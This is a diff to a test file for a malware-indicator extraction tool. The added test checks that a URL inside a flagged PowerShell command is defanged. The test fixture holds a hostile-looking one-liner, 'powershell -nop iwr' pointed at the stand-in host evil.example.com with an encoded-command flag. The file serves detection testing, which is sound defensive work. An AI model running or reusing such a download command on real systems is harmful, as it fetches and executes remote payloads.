@@ -2,7 +2,7 @@ import { test } from 'node:test';
 import { strict as assert } from 'node:assert';
 import { extractIocs, extractIocsFromText } from '../src/analyzers/iocs';
 import { parseCode } from '../src/parser';
-import { defang } from '../src/util';
+import { defang, renderIocValue } from '../src/util';
 import { readExample } from './helpers';
 
 function iocsFor(src: string) {
@@ -101,6 +101,17 @@ test('iocs: decodes a short atob() argument and recovers nested URL', () => {
   const i = iocsFor(`atob('${b64}')`);
   assert.ok(i.some(x => x.type === 'url' && x.value === 'https://hidden.bad/x'),
     `expected nested URL, got: ${i.map(x => x.type + ':' + x.value).join(', ')}`);
+});
+
+test('iocs: defang rewrites the URL embedded in a suspicious-command', () => {
+  const i = iocsFor("run('powershell -nop iwr http://evil.example.com/p -enc AAAA')");
+  const cmd = i.find(x => x.type === 'suspicious-command');
+  assert.ok(cmd, 'expected a suspicious-command IOC');
+  const rendered = renderIocValue(cmd!.type, cmd!.value, true);
+  assert.ok(rendered.includes('hxxp[://]evil[.]example[.]com/p'),
+    `URL not defanged inside command: ${rendered}`);
+  assert.ok(rendered.includes('-nop') && rendered.includes('-enc AAAA'),
+    `non-network parts were corrupted: ${rendered}`);
 });
 
 test('iocs: defang renders network indicators safely', () => {
